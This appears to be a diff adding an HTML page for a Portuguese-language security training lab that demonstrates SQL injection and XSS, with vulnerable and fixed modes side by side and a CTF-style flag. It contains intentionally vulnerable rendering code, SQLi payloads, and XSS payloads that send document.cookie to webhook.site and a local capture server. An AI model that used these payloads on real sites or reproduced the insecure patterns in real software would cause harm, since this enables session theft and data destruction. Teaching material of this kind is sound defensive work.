@@ -1,0 +1,1513 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Formulário de Inserção de Usuários</title>
+    <!-- ✅ OFFLINE: CSS Bootstrap local -->
+    <link href="assets/css/bootstrap.min.css" rel="stylesheet" />
+    <!-- ✅ OFFLINE: Fontes Google originais (local) -->
+    <link href="assets/css/fonts.css" rel="stylesheet" />
+    <style>
+      :root{
+        --cp-bg: #0b0f17;
+        --cp-panel: #0f1522;
+        --cp-accent: #00e6ff;
+        --cp-accent-2: #ff00cc;
+        --cp-text: #e6f7ff;
+        --cp-muted: #8aa0b3;
+        --cp-border: rgba(0,230,255,0.25);
+        --cp-glow: 0 0 12px rgba(0,230,255,0.55), 0 0 24px rgba(255,0,204,0.25);
+      }
+      body.bg-dark{
+        background: radial-gradient(1200px 800px at 10% -10%, rgba(255,0,204,0.08), transparent),
+                    radial-gradient(1000px 700px at 90% 110%, rgba(0,230,255,0.08), transparent),
+                    linear-gradient(180deg, #090d14 0%, var(--cp-bg) 100%);
+        color: var(--cp-text);
+        font-family: 'Share Tech Mono', system-ui, -apple-system, 'Segoe UI', Roboto, "Helvetica Neue", Arial, "Noto Sans", "Apple Color Emoji", "Segoe UI Emoji";
+        background-attachment: fixed;
+        min-height: 100%;
+      }
+      html, body { height: 100%; }
+      .navbar{
+        background: linear-gradient(90deg, rgba(0,0,0,0.9) 0%, #06090f 50%, rgba(0,0,0,0.9) 100%);
+        border-color: #1b2433 !important;
+      }
+      .navbar-brand{
+        font-family: 'Orbitron', sans-serif;
+        letter-spacing: 1px;
+        color: var(--cp-text) !important;
+        text-shadow: 0 0 6px rgba(0,230,255,0.6);
+      }
+      .card.bg-dark{
+        background-color: var(--cp-panel) !important;
+        border-color: #1b2433 !important;
+        box-shadow: 0 10px 30px rgba(0,0,0,0.35);
+      }
+      .form-control{
+        background-color: #0b1525 !important;
+        border-color: #1f2b3d !important;
+        color: var(--cp-text) !important;
+        caret-color: var(--cp-accent);
+      }
+      .form-control:focus{
+        border-color: var(--cp-accent) !important;
+        box-shadow: 0 0 0 0.2rem rgba(0,230,255,0.15), var(--cp-glow);
+      }
+      .btn-primary{
+        background: linear-gradient(135deg, var(--cp-accent) 0%, #36f3ff 40%, var(--cp-accent-2) 100%);
+        border: 0;
+        color: #051217;
+        text-shadow: 0 0 6px rgba(255,255,255,0.35);
+      }
+      .btn-primary:hover{
+        filter: brightness(1.1) saturate(1.1);
+        box-shadow: var(--cp-glow);
+      }
+      .btn-outline-light{
+        border-color: var(--cp-accent) !important;
+        color: var(--cp-accent) !important;
+      }
+      .btn-outline-light:hover{
+        background: var(--cp-accent) !important;
+        color: #051217 !important;
+        box-shadow: var(--cp-glow);
+      }
+      .nav-tabs{
+        border-color: #1b2433 !important;
+      }
+      .nav-tabs .nav-link{
+        color: var(--cp-muted);
+        border: none;
+      }
+      .nav-tabs .nav-link.active{
+        color: var(--cp-accent) !important;
+        border-bottom: 2px solid var(--cp-accent) !important;
+        background: transparent !important;
+        box-shadow: 0 4px 16px rgba(0,230,255,0.12);
+      }
+      .form-text{
+        color: var(--cp-muted) !important;
+      }
+      #xssOutput{
+        border-color: var(--cp-border) !important;
+        box-shadow: 0 0 0 0.15rem rgba(0,230,255,0.08);
+        min-height: 52px;
+      }
+      footer{
+        color: var(--cp-muted) !important;
+      }
+
+      /* ===== DESTAQUE DO USUÁRIO ===== */
+      #userInfo .badge {
+        background: linear-gradient(135deg, #667eea 0%, #764ba2 100%) !important;
+        border: 2px solid rgba(255, 255, 255, 0.1);
+        backdrop-filter: blur(10px);
+        animation: userGlow 2s ease-in-out infinite alternate;
+        transition: all 0.3s ease;
+      }
+
+      #userInfo .badge:hover {
+        transform: translateY(-2px);
+        box-shadow: 0 8px 25px rgba(102, 126, 234, 0.3);
+        border-color: rgba(255, 255, 255, 0.3);
+      }
+
+      @keyframes userGlow {
+        from {
+          box-shadow: 0 0 10px rgba(102, 126, 234, 0.5);
+        }
+        to {
+          box-shadow: 0 0 20px rgba(118, 75, 162, 0.7), 0 0 30px rgba(102, 126, 234, 0.3);
+        }
+      }
+
+      /* Indicador online pulsante */
+      #userInfo .bg-success {
+        animation: onlinePulse 1.5s ease-in-out infinite;
+      }
+
+      @keyframes onlinePulse {
+        0%, 100% {
+          opacity: 1;
+          transform: scale(1);
+        }
+        50% {
+          opacity: 0.7;
+          transform: scale(1.1);
+        }
+      }
+
+      /* Badge CONECTADO com efeito shimmer */
+      #userInfo .badge .badge {
+        background: linear-gradient(90deg, #28a745, #20c997, #28a745) !important;
+        background-size: 200% 100%;
+        animation: shimmer 2s linear infinite;
+        text-shadow: 0 0 10px rgba(40, 167, 69, 0.8);
+      }
+
+      @keyframes shimmer {
+        0% {
+          background-position: -200% 0;
+        }
+        100% {
+          background-position: 200% 0;
+        }
+      }
+    </style>
+  </head>
+  <body data-bs-theme="dark" class="bg-dark text-light d-flex flex-column min-vh-100">
+    <!-- Loading overlay para verificação de sessão -->
+    <div id="sessionCheckOverlay" class="position-fixed top-0 start-0 w-100 h-100 d-flex align-items-center justify-content-center bg-dark" style="z-index: 9999;">
+      <div class="text-center">
+        <div class="spinner-border text-primary mb-3" role="status">
+          <span class="visually-hidden">Verificando sessão...</span>
+        </div>
+        <p class="text-muted">Verificando autenticação...</p>
+      </div>
+    </div>
+
+    <nav class="navbar navbar-dark bg-black border-bottom border-secondary">
+      <div class="container">
+        <a class="navbar-brand" href="#">Lab de Segurança - Diego Marin</a>
+        <div class="d-flex align-items-center gap-3">
+          <span id="userInfo" class="d-none">
+            <span class="badge bg-gradient bg-primary d-flex align-items-center gap-2 px-3 py-2 rounded-pill shadow-sm">
+              <span class="position-relative">
+                🔐
+                <span class="position-absolute top-0 start-100 translate-middle p-1 bg-success border border-light rounded-circle">
+                  <span class="visually-hidden">Online</span>
+                </span>
+              </span>
+              <span id="userName" class="fw-semibold text-white">Carregando...</span>
+              <span class="badge bg-success bg-opacity-25 text-success rounded-pill px-2 py-1 small">
+                CONECTADO
+              </span>
+            </span>
+          </span>
+          <span class="text-secondary small d-none d-md-inline">Alternar demonstração segura</span>
+          <div class="form-check form-switch mb-0">
+            <input class="form-check-input" type="checkbox" role="switch" id="safeToggle" />
+            <label class="form-check-label" for="safeToggle">Versão corrigida</label>
+          </div>
+          <button id="logoutBtn" type="button" class="btn btn-sm btn-outline-light d-none">Sair</button>
+        </div>
+      </div>
+    </nav>
+
+    <div class="container py-5 flex-grow-1">
+      <div class="text-center mb-4">
+        <h1 class="h3 mb-1">Demo de Vulnerabilidades</h1>
+        <p class="text-secondary mb-0">Compare o comportamento vulnerável com a versão corrigida</p>
+      </div>
+
+      <div class="row justify-content-center">
+        <div class="col-12 col-md-10 col-lg-8">
+          <ul class="nav nav-tabs mb-4" id="vulnTabs" role="tablist">
+            <li class="nav-item" role="presentation">
+              <button class="nav-link active" id="sqli-tab" data-bs-toggle="tab" data-bs-target="#sqli" type="button" role="tab" aria-controls="sqli" aria-selected="true">SQL Injection</button>
+            </li>
+            <li class="nav-item" role="presentation">
+              <button class="nav-link" id="xss-tab" data-bs-toggle="tab" data-bs-target="#xss" type="button" role="tab" aria-controls="xss" aria-selected="false">XSS</button>
+            </li>
+          </ul>
+
+          <div class="tab-content" id="vulnTabsContent">
+            <div class="tab-pane fade show active" id="sqli" role="tabpanel" aria-labelledby="sqli-tab" tabindex="0">
+              <div class="d-flex justify-content-end mb-3">
+                <button id="toggleCriarUsuario" type="button" class="btn btn-outline-primary btn-sm">Criar usuário</button>
+              </div>
+
+              <form id="formInserir" class="form card bg-dark border border-secondary shadow-sm mb-4 d-none" aria-hidden="true">
+                <div class="card-body">
+                  <div class="d-flex align-items-center justify-content-between mb-2">
+                    <h2 class="h5 mb-0">Adicionar Usuário</h2>
+                  </div>
+                  <div class="mb-3">
+                    <label for="nomeIncluir" class="form-label">Nome</label>
+                    <input type="text" name="nome" id="nomeIncluir" class="form-control bg-dark text-light border-secondary" required />
+                    <div class="form-text text-secondary">Ex.: Maria Silva</div>
+                  </div>
+                  <div class="mb-3">
+                    <label for="emailIncluir" class="form-label">Email</label>
+                    <input type="email" name="email" id="emailIncluir" class="form-control bg-dark text-light border-secondary" required />
+                    <div class="form-text text-secondary">Ex.: maria@exemplo.com</div>
+                  </div>
+                  <div class="mb-3">
+                    <label for="senhaIncluir" class="form-label">Senha</label>
+                    <input type="password" name="senha" id="senhaIncluir" class="form-control bg-dark text-light border-secondary" required />
+                    <div class="form-text text-secondary">Use uma senha de demonstração</div>
+                  </div>
+                  <div class="d-grid">
+                    <input type="submit" class="btn btn-primary" value="Adicionar usuário" />
+                  </div>
+                  
+                  <!-- Área de resultado da inserção -->
+                  <div id="resultadoInserir" class="mt-3 d-none">
+                    <div id="loadingInserir" class="text-center d-none">
+                      <div class="spinner-border text-primary" role="status">
+                        <span class="visually-hidden">Adicionando...</span>
+                      </div>
+                      <p class="mt-2 text-muted">Adicionando usuário...</p>
+                    </div>
+                    <div id="conteudoResultadoInserir"></div>
+                  </div>
+                </div>
+              </form>
+
+              <form id="formBuscar" class="card bg-dark border border-secondary shadow-sm mb-4">
+                <div class="card-body">
+                  <div class="d-flex align-items-center justify-content-between mb-2">
+                    <div class="d-flex align-items-center gap-2">
+                      <h2 class="h5 mb-0">Buscar Usuários</h2>
+                      <button type="button" id="toggleExplicacaoSQL" class="btn btn-sm btn-outline-info rounded-circle p-0" style="width: 28px; height: 28px; line-height: 1;" title="Ver explicação sobre SQL Injection">?</button>
+                    </div>
+                    <span id="badgeBuscar" class="badge rounded-pill text-bg-danger">Inseguro</span>
+                  </div>
+                  <div class="mb-3">
+                    <label for="nome" class="form-label">Nome</label>
+                    <input type="text" name="nome" id="nome" class="form-control bg-dark text-light border-secondary" required />
+                    <div class="form-text text-secondary">Pesquise por parte do nome (usa LIKE)</div>
+                  </div>
+                  <div class="d-grid">
+                    <input type="submit" class="btn btn-outline-light" value="Buscar" />
+                  </div>
+                </div>
+              </form>
+
+              <!-- Área de resultados da busca -->
+              <div id="resultadosBusca" class="card bg-dark border border-secondary shadow-sm mb-4 d-none">
+                <div class="card-body">
+                  <h5 class="card-title text-info">Resultados da Busca</h5>
+                  <div id="loadingBusca" class="text-center d-none">
+                    <div class="spinner-border text-primary" role="status">
+                      <span class="visually-hidden">Carregando...</span>
+                    </div>
+                    <p class="mt-2 text-muted">Buscando usuários...</p>
+                  </div>
+                  <div id="conteudoResultados"></div>
+                  
+                  <!-- Mensagem divertida para modo seguro -->
+                  <div id="sqlSafeModeAlert" class="alert alert-success alert-dismissible fade d-none" role="alert">
+                    🛡️ Nice try, hacker! Mas aqui tá protegido 😎 Seu SQL Injection foi bloqueado pelos prepared statements. Tente no modo vulnerável! 
+                    <button type="button" class="btn-close" id="closeSqlAlert" aria-label="Close"></button>
+                  </div>
+                  
+                  <!-- Mensagem especial para flag encontrada -->
+                  <div id="flagFoundAlert" class="alert alert-warning alert-dismissible fade d-none" role="alert">
+                    🏆 <strong>PARABÉNS! FLAG ENCONTRADA!</strong> 🏆<br>
+                    Você conseguiu extrair dados através de SQL Injection!<br>
+                    <small class="text-muted">Isso demonstra o poder destrutivo desta vulnerabilidade.</small>
+                    <button type="button" class="btn-close" id="closeFlagAlert" aria-label="Close"></button>
+                  </div>
+                </div>
+              </div>
+
+              <!-- Explicação SQL Injection -->
+              <div id="explicacaoSQLCard" class="card bg-dark border border-secondary mt-3 d-none">
+                <div class="card-body">
+                  <h6 class="text-info mb-2">ℹ️ Como funciona SQL Injection?</h6>
+                  <div id="modoSeguroSQL" class="d-none">
+                    <p class="mb-2 small"><strong>🔒 MODO SEGURO (Prepared Statements):</strong></p>
+                    <p class="mb-1 small">✅ Usa <code>PDO::prepare()</code> ou <code>mysqli_prepare()</code></p>
+                    <p class="mb-1 small">✅ Parâmetros são tratados como dados, nunca como código SQL</p>
+                    <p class="mb-1 small">✅ O banco separa a query da entrada do usuário</p>
+                    <p class="mb-1 small text-muted"><code>$stmt = $pdo->prepare("SELECT * FROM users WHERE nome LIKE ?");</code></p>
+                    <p class="mb-0 small text-success">📚 Correção: Use Prepared Statements ou ORM com parâmetros vinculados</p>
+                  </div>
+                  <div id="modoInseguroSQL" class="d-none">
+                    <p class="mb-2 small"><strong>🔓 MODO VULNERÁVEL (Concatenação Direta):</strong></p>
+                    <p class="mb-1 small">❌ Concatena input do usuário diretamente na query SQL</p>
+                    <p class="mb-1 small">❌ Permite injeção de comandos SQL maliciosos</p>
+                    <p class="mb-1 small text-muted"><code>$sql = "SELECT * FROM users WHERE nome LIKE '%$nome%'";</code></p>
+                    <p class="mb-2 small"><strong>⚠️ Exemplos de Payloads:</strong></p>
+                    <p class="mb-1 small">• <code>' OR '1'='1</code> - retorna todos os registros</p>
+                    <p class="mb-1 small">• <code>'; DROP TABLE users; --</code> - apaga tabela</p>
+                    <p class="mb-1 small">• <code>' UNION SELECT user, password FROM admin --</code> - rouba dados</p>
+                    <p class="mb-0 small text-danger">⚠️ Vulnerabilidade: Permite roubo, modificação ou destruição de dados</p>
+                  </div>
+                </div>
+              </div>
+            </div>
+
+            <div class="tab-pane fade" id="xss" role="tabpanel" aria-labelledby="xss-tab" tabindex="0">
+              <!-- XSS Refletido -->
+              <form class="card bg-dark border border-secondary shadow-sm mb-4">
+                <div class="card-body">
+                  <div class="d-flex align-items-center justify-content-between mb-2">
+                    <div class="d-flex align-items-center gap-2">
+                      <h2 class="h5 mb-0">🔴 XSS Refletido</h2>
+                      <button type="button" id="toggleExplicacao" class="btn btn-sm btn-outline-info rounded-circle p-0" style="width: 28px; height: 28px; line-height: 1;" title="Ver explicação sobre a vulnerabilidade">?</button>
+                    </div>
+                    <span id="badgeXss" class="badge rounded-pill text-bg-danger">Inseguro</span>
+                  </div>
+                  <div class="mb-3">
+                    <label for="nomeXss" class="form-label">Digite seu nome</label>
+                    <input type="text" name="nome" id="nomeXss" class="form-control bg-dark text-light border-secondary" />
+                    <div class="form-text text-secondary">Teste: <code>&lt;img src=x onerror=alert('XSS')&gt;</code></div>
+                  </div>
+                  <div class="d-grid">
+                    <input type="submit" class="btn btn-outline-light" value="Enviar" />
+                  </div>
+                  <div class="small text-muted mt-2">O resultado será exibido abaixo.</div>
+                  <div id="xssOutput" class="mt-2 p-3 border border-secondary rounded"></div>
+                </div>
+              </form>
+
+              <!-- Sistema de Comentários (XSS Stored) -->
+              <form id="formComentarios" class="card bg-dark border border-secondary shadow-sm mb-4">
+                <div class="card-body">
+                  <div class="d-flex align-items-center justify-content-between mb-2">
+                    <h2 class="h5 mb-0">🔥 XSS Stored - Sistema de Comentários</h2>
+                    <span id="badgeComments" class="badge rounded-pill text-bg-danger">Inseguro</span>
+                  </div>
+                  <div class="mb-3">
+                    <label for="comentarioTexto" class="form-label">Seu comentário</label>
+                    <textarea id="comentarioTexto" name="comentario" class="form-control bg-dark text-light border-secondary" rows="3" required></textarea>
+                    <div class="form-text text-secondary">
+                      <strong>💡 Payloads de teste para demonstração:</strong><br>
+                      <small class="d-block mt-1">
+                        • <code>&lt;img src=x onerror="alert(document.cookie)"&gt;</code> - Básico<br>
+                        • <code>&lt;img src=x onerror="fetch('http://host.docker.internal:8000?cookie='+document.cookie)"&gt;</code> - Para Docker<br>
+                        • <code>&lt;img src=x onerror="fetch('http://localhost:8000?cookie='+document.cookie)"&gt;</code> - Direto<br>
+                        • <code>&lt;script&gt;navigator.sendBeacon('//webhook.site/SEU-ID', document.cookie)&lt;/script&gt;</code> - Webhook
+                      </small>
+                      <small class="text-warning d-block mt-2">
+                        ⚠️ <strong>Para Docker:</strong> Use <code>host.docker.internal</code> em vez de <code>localhost</code>
+                      </small>
+                    </div>
+                  </div>
+                  <div class="d-grid">
+                    <input type="submit" class="btn btn-primary" value="Publicar Comentário" />
+                  </div>
+                  
+                  <!-- Área de resultado do comentário -->
+                  <div id="resultadoComentario" class="mt-3 d-none">
+                    <div id="loadingComentario" class="text-center d-none">
+                      <div class="spinner-border text-primary" role="status">
+                        <span class="visually-hidden">Publicando...</span>
+                      </div>
+                      <p class="mt-2 text-muted">Publicando comentário...</p>
+                    </div>
+                    <div id="conteudoResultadoComentario"></div>
+                  </div>
+                </div>
+              </form>
+
+              <!-- Lista de Comentários -->
+              <div class="card bg-dark border border-secondary shadow-sm mb-4">
+                <div class="card-body">
+                  <div class="d-flex align-items-center justify-content-between mb-3">
+                    <h5 class="text-info mb-0">💬 Comentários Publicados</h5>
+                    <button id="refreshComments" type="button" class="btn btn-sm btn-outline-light">Atualizar</button>
+                  </div>
+                  <div id="comentariosList" class="mb-2">
+                    <div class="text-center text-muted">
+                      <div class="spinner-border spinner-border-sm" role="status">
+                        <span class="visually-hidden">Carregando...</span>
+                      </div>
+                      <span class="ms-2">Carregando comentários...</span>
+                    </div>
+                  </div>
+                </div>
+              </div>
+
+              <!-- Alertas -->
+              <div id="xssDetectAlert" class="alert alert-success alert-dismissible fade d-none" role="alert">
+                🛡️ Nice try, hacker! Mas aqui tá protegido 😎 Seu XSS foi sanitizado e transformado em texto inofensivo. Tente no modo vulnerável! 
+                <button type="button" class="btn-close" id="closeXssAlert" aria-label="Close"></button>
+              </div>
+
+              <!-- Alerta de Roubo de Cookie Detectado -->
+              <div id="cookieStealAlert" class="alert alert-warning alert-dismissible fade d-none" role="alert">
+                🚨 <strong>COOKIE ROUBADO DETECTADO!</strong><br>
+                <span id="stolenCookieData"></span><br>
+                <small class="text-muted">Em um cenário real, estes dados teriam sido enviados para o servidor do atacante.</small>
+                <button type="button" class="btn-close" id="closeCookieAlert" aria-label="Close"></button>
+              </div>
+              
+              <!-- Comentários explicativos sobre a vulnerabilidade -->
+              <div id="explicacaoXSSCard" class="card bg-dark border border-secondary mt-3 d-none">
+                <div class="card-body">
+                  <h6 class="text-info mb-2">ℹ️ Como funcionam os tipos de XSS?</h6>
+                  
+                  <div class="mb-3">
+                    <h6 class="text-warning">🔴 XSS Refletido (Reflected)</h6>
+                    <p class="small text-muted">Payload é refletido imediatamente na resposta, não é armazenado.</p>
+                  </div>
+                  
+                  <div class="mb-3">
+                    <h6 class="text-danger">🔥 XSS Stored (Persistente)</h6>
+                    <p class="small text-muted">Payload é salvo no banco de dados e executado toda vez que alguém visualiza.</p>
+                  </div>
+                  
+                  <div id="modoSeguroExplicacao" class="d-none">
+                    <p class="mb-2 small"><strong>🔒 MODO SEGURO ATIVO:</strong></p>
+                    <p class="mb-1 small">✅ <strong>Sanitização:</strong> HTML é escapado com <code>htmlspecialchars()</code></p>
+                    <p class="mb-1 small">✅ <strong>CSP:</strong> Content Security Policy bloqueia scripts inline</p>
+                    <p class="mb-1 small">✅ <strong>HttpOnly Cookies:</strong> Cookies inacessíveis via JavaScript</p>
+                    <p class="mb-1 small">✅ <strong>Validação:</strong> Input é validado antes de ser salvo</p>
+                    <p class="mb-0 small text-success">📚 Proteção ativa contra XSS Refletido e Stored</p>
+                  </div>
+                  <div id="modoInseguroExplicacao" class="d-none">
+                    <p class="mb-2 small"><strong>🔓 MODO VULNERÁVEL ATIVO:</strong></p>
+                    <p class="mb-1 small">❌ <strong>Sem sanitização:</strong> HTML injetado é executado diretamente</p>
+                    <p class="mb-1 small">❌ <strong>Stored XSS:</strong> Payloads ficam permanentes no banco</p>
+                    <p class="mb-1 small">❌ <strong>Cookies acessíveis:</strong> <code>document.cookie</code> é legível</p>
+                    <p class="mb-2 small"><strong>⚠️ Payloads de Exemplo:</strong></p>
+                    <p class="mb-1 small">• <code>&lt;script&gt;alert('XSS')&lt;/script&gt;</code></p>
+                    <p class="mb-1 small">• <code>&lt;img src=x onerror=alert(document.cookie)&gt;</code></p>
+                    <p class="mb-1 small">• <code>&lt;img src=x onerror="fetch('http://host.docker.internal:8000?c='+document.cookie)"&gt;</code></p>
+                    <p class="mb-1 small">• <code>&lt;script&gt;navigator.sendBeacon('//webhook.site/ID', document.cookie)&lt;/script&gt;</code></p>
+                    <div class="bg-warning bg-opacity-10 border border-warning rounded p-2 mt-2">
+                      <p class="mb-1 small text-warning"><strong>🐳 Dica Docker:</strong></p>
+                      <p class="mb-1 small">Use <code>host.docker.internal</code> em vez de <code>localhost</code> para acessar o host</p>
+                      <p class="mb-0 small">Ou teste com <code>webhook.site</code> para capturar requisições online</p>
+                    </div>
+                    <p class="mb-0 small text-danger mt-2">⚠️ Risco: Roubo de sessão, redirecionamento, keylogger, defacement</p>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <div class="py-5"></div>
+    </div>
+
+    <footer class="mt-auto pt-4 pb-4 border-top border-secondary text-center text-secondary small">
+      Criado por Diego Marin
+    </footer>
+
+    <script>
+      console.log('Script iniciado - DOM carregado');
+      
+      // ============================================
+      // Verificação de Sessão
+      // ============================================
+      let currentUserId = null; // Armazena o ID do usuário atual
+      checkSession();
+      
+      function checkSession() {
+        fetch('check_session.php')
+          .then(response => response.json())
+          .then(data => {
+            const overlay = document.getElementById('sessionCheckOverlay');
+            
+            if (data.logged_in) {
+              // Usuário logado - continua na página
+              const userName = document.getElementById('userName');
+              const userInfo = document.getElementById('userInfo');
+              const logoutBtn = document.getElementById('logoutBtn');
+              
+              if (userName) userName.textContent = data.user.nome;
+              if (userInfo) userInfo.classList.remove('d-none');
+              if (logoutBtn) logoutBtn.classList.remove('d-none');
+              
+              // Armazena o ID do usuário atual para controle de permissões
+              currentUserId = data.user.id;
+              
+              // Remove overlay
+              if (overlay) overlay.remove();
+              
+              // Verifica se já existe session_id (para permitir session hijacking)
+              const existingSessionId = document.cookie.match(/session_id=([^;]+)/);
+              
+              if (!existingSessionId) {
+                // Define cookie com flag de demonstração apenas se não existir
+                document.cookie = "session_id=" + data.session_id + "; path=/; SameSite=Lax";
+                document.cookie = "flag={DMLAB}V0c3_3xpl0r0u_XSS; path=/; SameSite=Lax";
+              } else {
+                // Para demonstração de session hijacking - mantém o cookie existente
+                console.log('🕵️ Session hijacking detectado: mantendo session_id existente', existingSessionId[1]);
+                document.cookie = "flag={DMLAB}V0c3_3xpl0r0u_XSS; path=/; SameSite=Lax";
+              }
+              
+              // Intercepta tentativas de roubo de cookie
+              setupCookieStealDetection();
+              
+            } else {
+              // Usuário não logado - redireciona para login
+              console.log('Usuário não autenticado, redirecionando...');
+              setTimeout(() => {
+                window.location.href = 'index.html';
+              }, 1500);
+            }
+          })
+          .catch(error => {
+            console.error('Erro ao verificar sessão:', error);
+            // Em caso de erro, redireciona para login
+            setTimeout(() => {
+              window.location.href = 'index.html';
+            }, 2000);
+          });
+      }
+      
+      // Função para detectar tentativas de roubo de cookie
+      function setupCookieStealDetection() {
+        // Intercepta fetch() para detectar tentativas de roubo
+        const originalFetch = window.fetch;
+        window.fetch = function(...args) {
+          const url = args[0];
+          const safeToggleEl = document.getElementById('safeToggle');
+          const isSafe = !!(safeToggleEl && safeToggleEl.checked);
+          
+          // MODO SEGURO: Bloqueia e mostra alerta
+          if (isSafe && typeof url === 'string' && (url.includes('cookie') || url.includes('document.cookie'))) {
+            showCookieStealAlert(document.cookie);
+            // Bloqueia a requisição
+            return Promise.reject(new Error('Requisição bloqueada pela proteção XSS'));
+          }
+          
+          // MODO INSEGURO: Permite a requisição real, mas mostra alerta educativo
+          if (!isSafe && typeof url === 'string' && (url.includes('cookie') || url.includes('document.cookie'))) {
+            console.log('🚨 DEMONSTRAÇÃO: Roubo de cookie detectado!', {
+              url: url,
+              cookies: document.cookie,
+              timestamp: new Date().toISOString()
+            });
+            
+            // Mostra alerta educativo APÓS permitir a requisição
+            setTimeout(() => {
+              showCookieStealAlert(document.cookie);
+            }, 1000);
+          }
+          
+          return originalFetch.apply(this, args);
+        };
+        
+        // Detecta tentativas de acesso direto ao document.cookie (só no modo seguro)
+        let cookieAccessCount = 0;
+        const originalCookieDescriptor = Object.getOwnPropertyDescriptor(Document.prototype, 'cookie') || 
+                                        Object.getOwnPropertyDescriptor(HTMLDocument.prototype, 'cookie');
+        
+        Object.defineProperty(document, 'cookie', {
+          get: function() {
+            const safeToggleEl = document.getElementById('safeToggle');
+            const isSafe = !!(safeToggleEl && safeToggleEl.checked);
+            
+            cookieAccessCount++;
+            
+            // MODO SEGURO: Detecta e bloqueia após alguns acessos
+            if (isSafe && cookieAccessCount > 5) {
+              setTimeout(() => showCookieStealAlert(originalCookieDescriptor.get.call(document)), 100);
+            }
+            
+            return originalCookieDescriptor.get.call(document);
+          },
+          set: function(value) {
+            return originalCookieDescriptor.set.call(document, value);
+          }
+        });
+      }
+      
+      function showCookieStealAlert(cookies) {
+        const alert = document.getElementById('cookieStealAlert');
+        const dataSpan = document.getElementById('stolenCookieData');
+        if (alert && dataSpan) {
+          dataSpan.textContent = `Dados capturados: ${cookies}`;
+          alert.classList.remove('d-none');
+          alert.classList.add('show');
+          alert.style.display = 'block';
+        }
+      }
+      
+      // ============================================
+      // Setup Logout
+      // ============================================
+      const logoutBtn = document.getElementById('logoutBtn');
+      if (logoutBtn) {
+        logoutBtn.addEventListener('click', function() {
+          fetch('logout.php', { method: 'POST' })
+            .then(() => {
+              window.location.href = 'index.html';
+            })
+            .catch(() => {
+              window.location.href = 'index.html';
+            });
+        });
+      }
+      
+      // ============================================
+      // XSS Tab Functions
+      // ============================================
+      const queryString = window.location.search;
+      const urlParams = new URLSearchParams(queryString);
+      const safeToggleEl = document.getElementById('safeToggle');
+      const nomeInput = document.getElementById('nomeXss');
+
+      // Preenche o input com a query se vier pela URL
+      const initialNome = urlParams.get('nome');
+      if (initialNome && nomeInput && !nomeInput.value) {
+        nomeInput.value = initialNome;
+      }
+
+      // Função que executa scripts encontrados dentro de um HTML injetado
+      function executeScriptsFromHtml(html) {
+        // Regex que captura tags de script
+        const scriptTag = 'script';
+        const scriptRegex = new RegExp('<' + scriptTag + '\\b([^>]*)>([\\s\\S]*?)<\\/' + scriptTag + '>', 'gi');
+        let match;
+        while ((match = scriptRegex.exec(html))) {
+          const attrText = match[1] || '';
+          const scriptContent = match[2] || '';
+
+          // procurar src dentro dos atributos
+          const srcMatch = /src\s*=\s*['"]([^'"]+)['"]/i.exec(attrText);
+          if (srcMatch && srcMatch[1]) {
+            // script externo
+            const s = document.createElement('script');
+            s.src = srcMatch[1];
+            document.body.appendChild(s);
+
+            // opcional: remover após carregamento
+            s.addEventListener('load', () => { try { document.body.removeChild(s); } catch (e) {} });
+            s.addEventListener('error', () => { try { document.body.removeChild(s); } catch (e) {} });
+          } else {
+            // script inline
+            try {
+              const s = document.createElement('script');
+              s.type = 'text/javascript';
+              s.appendChild(document.createTextNode(scriptContent));
+              document.body.appendChild(s);
+              document.body.removeChild(s);
+            } catch (e) {
+              // fallback
+              const s2 = document.createElement('script');
+              s2.type = 'text/javascript';
+              s2.text = scriptContent;
+              document.body.appendChild(s2);
+              document.body.removeChild(s2);
+            }
+          }
+        }
+      }
+
+      // Função principal que renderiza o resultado do XSS
+      function renderXss() {
+        const out = document.getElementById('xssOutput');
+        if (!out) return; // Verificação de segurança
+        
+        const nomeVal = nomeInput ? nomeInput.value : (urlParams.get('nome') || '');
+
+        // limpar saída atual
+        out.innerHTML = '';
+        const detectAlert = document.getElementById('xssDetectAlert');
+        
+        // Sempre oculta o alerta ao renderizar (será mostrado apenas no submit do form)
+        if (detectAlert) {
+          detectAlert.classList.add('d-none');
+          detectAlert.classList.remove('show');
+          detectAlert.style.display = 'none';
+        }
+
+        if (nomeVal) {
+          if (safeToggleEl && safeToggleEl.checked) {
+            // ============================================================
+            // ✅ MODO SEGURO - CORREÇÃO DA VULNERABILIDADE XSS
+            // ============================================================
+            // CORREÇÃO: Usa textContent em vez de innerHTML
+            // - textContent trata tudo como texto puro (não interpreta HTML)
+            // - Tags HTML são automaticamente escapadas: <script> vira &lt;script&gt;
+            // - Eventos inline (onerror, onload) não executam
+            // - Proteção total contra XSS (Cross-Site Scripting)
+            out.textContent = `Olá, ${nomeVal}!`;
+            // ============================================================
+          } else {
+            // ============================================================
+            // ❌ MODO VULNERÁVEL - VULNERABILIDADE XSS ATIVA
+            // ============================================================
+            // VULNERABILIDADE: Concatena input do usuário diretamente no HTML
+            const html = `<p>Olá, ${nomeVal}!</p>`;
+            // ⚠️ PROBLEMA: Se nomeVal contém HTML/JS malicioso, será injetado aqui
+
+            // Tenta remover tags <script>, mas NÃO é suficiente!
+            const cleaned = html.replace(/<script[\s\S]*?<\/script>/gi, '');
+            // ⚠️ PROBLEMA: Ainda permite XSS via eventos inline como:
+            // <img src=x onerror=alert(document.cookie)>
+            // <svg onload=alert(1)>
+
+            // VULNERABILIDADE: innerHTML interpreta e executa HTML malicioso
+            out.innerHTML = cleaned;
+            // ⚠️ Eventos inline (onerror, onload, etc) EXECUTAM AUTOMATICAMENTE
+
+            // Executa manualmente scripts que foram removidos (para demo completa)
+            executeScriptsFromHtml(html);
+            // ⚠️ RISCO: Permite execução de JavaScript arbitrário do usuário
+            // ⚠️ IMPACTO: Atacante pode roubar cookies, sessões, executar ações, etc.
+            // ============================================================
+          }
+        } else {
+          out.textContent = '';
+        }
+      }
+
+      // ============================================
+      // Handler para fechar o alerta sem remover do DOM
+      // ============================================
+      const closeXssAlertBtn = document.getElementById('closeXssAlert');
+      if (closeXssAlertBtn) {
+        closeXssAlertBtn.addEventListener('click', function() {
+          const detectAlert = document.getElementById('xssDetectAlert');
+          if (detectAlert) {
+            detectAlert.classList.add('d-none');
+            detectAlert.classList.remove('show');
+            detectAlert.style.display = 'none';
+          }
+        });
+      }
+
+      // ============================================
+      // Handler para toggle da explicação XSS
+      // ============================================
+      const toggleExplicacaoBtn = document.getElementById('toggleExplicacao');
+      const explicacaoCard = document.getElementById('explicacaoXSSCard');
